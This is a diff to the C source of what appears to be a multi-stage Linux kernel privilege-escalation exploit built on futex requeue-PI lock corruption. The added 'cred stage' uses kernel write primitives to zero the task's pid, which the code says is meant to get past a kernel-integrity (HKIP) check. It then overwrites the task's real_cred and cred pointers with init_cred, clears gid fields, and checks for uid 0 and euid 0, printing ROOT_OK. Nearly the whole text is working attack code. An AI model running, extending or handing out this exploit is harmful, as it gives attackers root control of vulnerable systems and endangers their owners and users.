@@ -1106,9 +1106,9 @@ static int stage3_oracle(uint64_t S) {
  * leftmost=ph).  After the chain the lock tree has ph->rb_right = waiter, so
  * MSG_PEEK of the S dgram yields the current waiter address E-0x190.
  * ---------------------------------------------------------------------------- */
-#define S6_NSLOT        7
+#define S6_NSLOT        8
 static const uint32_t s6_slots[S6_NSLOT] = {
-    0x920u, 0xA80u, 0xB00u, 0xB80u, 0xCA0u, 0xD20u, 0xDA0u
+    0x920u, 0xA80u, 0xB00u, 0xB80u, 0xCA0u, 0xD20u, 0xDA0u, 0x700u
 };
 #define S6_MAGIC_L      0xE30u
 #define S6_MAGIC_R      0xE50u
@@ -1134,6 +1134,9 @@ static uint32_t g_s6_cwait, g_s6_ctarget, g_s6_cchain;
 static volatile int g_s6_carrier_cmd = 0;
 static volatile int g_s6_carrier_done = 0;
 static volatile int g_s6_carrier_err = 0;
+static volatile int g_s6_rootgo = 0, g_s6_t_done = 0;
+static volatile int g_s6_t_uid = -1, g_s6_t_euid = -1, g_s6_t_gid = -1;
+static volatile int g_s6_t_suid_ret = -99, g_s6_t_suid_err = 0;
 
 static void s6_build_payload(uint8_t *pg, uint64_t S) {
     s3o_build_payload(pg, S);   /* oracle layout + optional probe lock */
@@ -1260,15 +1263,28 @@ static void *s6_combo_waiter_fn(void *arg) {
         s3_cpu_relax();
     struct timespec ts2;
     clock_gettime(CLOCK_MONOTONIC, &ts2);
-    ts2.tv_sec += 60;
+    ts2.tv_sec += 12;   /* main needs ~10.6s for leak + pid0 + cred + gidfix */
     __atomic_store_n(&g_s3_t_waiting, 1, __ATOMIC_RELEASE);
     long wr2 = futex6(pw2, 11 /*WAIT_REQUEUE_PI*/ | FUTEX_PRIVATE_FLAG,
                       0, &ts2, pt2, 0);
     g_s3_wait_ret = (int)wr2;
     g_s3_wait_errno = errno;
-    /* only reached if the wait woke (60s timeout): avoid any further stack use
-     * that could matter; leak is already done by then */
     __atomic_store_n(&g_s6_carrier_done, 2, __ATOMIC_RELEASE);
+    /* spin until main has finished pid0 + real_cred + cred + gidfix */
+    while (!__atomic_load_n(&g_s6_rootgo, __ATOMIC_ACQUIRE))
+        s3_cpu_relax();
+    long ru = syscall(__NR_getuid);
+    __atomic_store_n(&g_s6_t_uid, (int)ru, __ATOMIC_RELAXED);
+    long re = syscall(__NR_geteuid);
+    __atomic_store_n(&g_s6_t_euid, (int)re, __ATOMIC_RELAXED);
+    long rg = syscall(__NR_getgid);
+    __atomic_store_n(&g_s6_t_gid, (int)rg, __ATOMIC_RELAXED);
+    errno = 0;
+    long rs = syscall(__NR_setuid, 0); /* exercises prepare_creds/HKIP (pid==0) */
+    int rse = errno;
+    __atomic_store_n(&g_s6_t_suid_ret, (int)rs, __ATOMIC_RELAXED);
+    __atomic_store_n(&g_s6_t_suid_err, rse, __ATOMIC_RELAXED);
+    __atomic_store_n(&g_s6_t_done, 1, __ATOMIC_RELEASE);
     for (;;) pause();
     return NULL;
 }
@@ -1476,6 +1492,57 @@ static int s6_test_writes(uint64_t S, int combo0) {
     return ok == 7 ? 0 : 6;
 }
 
+static int s6_cred_stage(uint64_t S, uint64_t task) {
+    uint64_t init_cred = X27_INIT_CRED + g_s6_slide;
+    uint64_t pid_addr = task + X27_TASK_PID_OFF;
+    int rc;
+    printf("[s6c] task=%#llx init_cred=%#llx pid@%#llx t=%llums\n",
+           (unsigned long long)task, (unsigned long long)init_cred,
+           (unsigned long long)pid_addr, (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    /* 1. pid=0 (and tgid=0): HKIP prepare_creds gate uses pid==0 */
+    rc = s6_do_round(S, s6_slots[4], pid_addr - 8, 0, 0, 0, 0, NULL);
+    if (rc) { printf("[s6c] pid0 round failed rc=%d\n", rc); fflush(stdout); return rc; }
+    printf("[s6c] pid0 ok t=%llums\n", (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    /* 2. real_cred = init_cred (left variant: *(L)=pc, side *(pc+8)=L) */
+    rc = s6_do_round(S, s6_slots[5], init_cred, 0,
+                     task + X27_TASK_REAL_CRED_OFF, 0, 0, NULL);
+    if (rc) { printf("[s6c] real_cred round failed rc=%d\n", rc); fflush(stdout); return rc; }
+    printf("[s6c] real_cred ok t=%llums\n", (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    /* 3. cred = init_cred */
+    rc = s6_do_round(S, s6_slots[6], init_cred, 0,
+                     task + X27_TASK_CRED_OFF, 0, 0, NULL);
+    if (rc) { printf("[s6c] cred round failed rc=%d\n", rc); fflush(stdout); return rc; }
+    printf("[s6c] cred ok t=%llums\n", (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    /* 4. gidfix: *(init_cred+8)=0 (clears side-written gid/suid) */
+    rc = s6_do_round(S, s6_slots[7], init_cred, 0, 0, 0, 0, NULL);
+    if (rc) { printf("[s6c] gidfix round failed rc=%d\n", rc); fflush(stdout); return rc; }
+    printf("[s6c] gidfix ok t=%llums\n", (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    /* 5. release carrier T and collect its credential view */
+    __atomic_store_n(&g_s6_rootgo, 1, __ATOMIC_RELEASE);
+    int i;
+    for (i = 0; i < 5000 && !__atomic_load_n(&g_s6_t_done, __ATOMIC_ACQUIRE); i++)
+        usleep(1000);
+    int done = __atomic_load_n(&g_s6_t_done, __ATOMIC_ACQUIRE);
+    int uid = __atomic_load_n(&g_s6_t_uid, __ATOMIC_RELAXED);
+    int euid = __atomic_load_n(&g_s6_t_euid, __ATOMIC_RELAXED);
+    int gid = __atomic_load_n(&g_s6_t_gid, __ATOMIC_RELAXED);
+    int sr = __atomic_load_n(&g_s6_t_suid_ret, __ATOMIC_RELAXED);
+    int se = __atomic_load_n(&g_s6_t_suid_err, __ATOMIC_RELAXED);
+    printf("[s6c] ROOT_CHECK done=%d uid=%d euid=%d gid=%d setuid0=%d/%d -> %s t=%llums\n",
+           done, uid, euid, gid, sr, se,
+           (done && uid == 0 && euid == 0) ? "ROOT_OK" : "ROOT_FAIL",
+           (unsigned long long)(now_ms() - g_t0));
+    fflush(stdout);
+    if (!done) return 6;
+    if (uid != 0 || euid != 0) return 7;
+    return 0;
+}
+
 static int s6_task_leak(uint64_t S, uint64_t combo_waiter) {
     if (!combo_waiter) {
         printf("[s6l] no combo waiter address\n");
@@ -1565,7 +1632,7 @@ static int s6_task_leak(uint64_t S, uint64_t combo_waiter) {
            __atomic_load_n(&g_s6_carrier_done, __ATOMIC_ACQUIRE),
            (unsigned long long)(now_ms() - g_t0));
     fflush(stdout);
-    return 0;
+    return s6_cred_stage(S, task);
 }
 
 static int stage6_root(uint64_t S) {
@@ -1591,7 +1658,7 @@ static int stage6_root(uint64_t S) {
     fflush(stdout);
     if (g_root_leak) {
         rc = s6_task_leak(S, g_s6_combo_waiter);
-        printf("[s6] task leak rc=%d task=%#llx t=%llums\n", rc,
+        printf("[s6] cred stage rc=%d task=%#llx t=%llums\n", rc,
                (unsigned long long)g_s6_task,
                (unsigned long long)(now_ms() - g_t0));
         fflush(stdout);
